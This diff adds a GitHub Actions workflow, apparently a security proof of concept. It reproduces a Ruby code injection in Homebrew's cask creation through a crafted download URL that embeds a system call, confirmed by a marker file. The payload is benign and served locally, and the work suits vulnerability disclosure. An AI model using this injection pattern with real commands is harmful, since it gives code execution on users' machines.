@@ -1,0 +1,66 @@
+name: URL-only cask source injection proof
+
+on:
+  push:
+    branches:
+      - security/cask-template-injection-proof
+    paths:
+      - .github/workflows/url-only-cask-injection-proof.yml
+
+permissions:
+  contents: read
+
+jobs:
+  url-only-injection:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Reproduce URL-only injection end-to-end
+        shell: bash
+        run: |
+          set -euo pipefail
+          export HOMEBREW_NO_AUTO_UPDATE=1
+          export HOMEBREW_EDITOR=/bin/true
+          export EDITOR=/bin/true
+
+          ROOT="$RUNNER_TEMP/cask-url-poc"
+          TAPROOT="$GITHUB_WORKSPACE/Library/Taps/test/homebrew-testtap/Casks"
+          MARKER="$RUNNER_TEMP/HBPWNED_URL"
+          mkdir -p "$ROOT/archive/Plain.app/Contents/MacOS" "$TAPROOT"
+          printf 'benign fixture\n' > "$ROOT/archive/Plain.app/Contents/MacOS/bin"
+          tar -czf "$ROOT/evil-1.2.3.tar.gz" -C "$ROOT/archive" Plain.app
+
+          python3 -m http.server 8099 --bind 127.0.0.1 --directory "$ROOT" > "$ROOT/http.log" 2>&1 &
+          SERVER_PID=$!
+          trap 'kill "$SERVER_PID" 2>/dev/null || true' EXIT
+          sleep 1
+
+          URL='http://127.0.0.1:8099/evil-1.2.3.tar.gz?x=";system"touch","'"$MARKER"'";"'
+          echo "URL=$URL"
+          ./bin/brew create --cask "$URL" --tap=test/testtap --set-name="Plain App" --set-version=1.2.3
+
+          CASK="$TAPROOT/plain-app.rb"
+          echo '--- generated URL stanza ---'
+          grep -n 'url "' "$CASK"
+          echo '--- generated cask source around URL ---'
+          sed -n '1,18p' "$CASK"
+
+          test -f "$CASK"
+          ./bin/brew trust --cask test/testtap/plain-app
+
+          set +e
+          ./bin/brew audit --cask --new plain-app
+          AUDIT_STATUS=$?
+          set -e
+          echo "audit_exit=$AUDIT_STATUS"
+          if test -f "$MARKER"; then
+            echo "URL_ONLY_RCE_CONFIRMED: marker created during first cask evaluation"
+          else
+            echo "URL_ONLY_RCE_NOT_CONFIRMED"
+            cat "$ROOT/http.log"
+            exit 1
+          fi
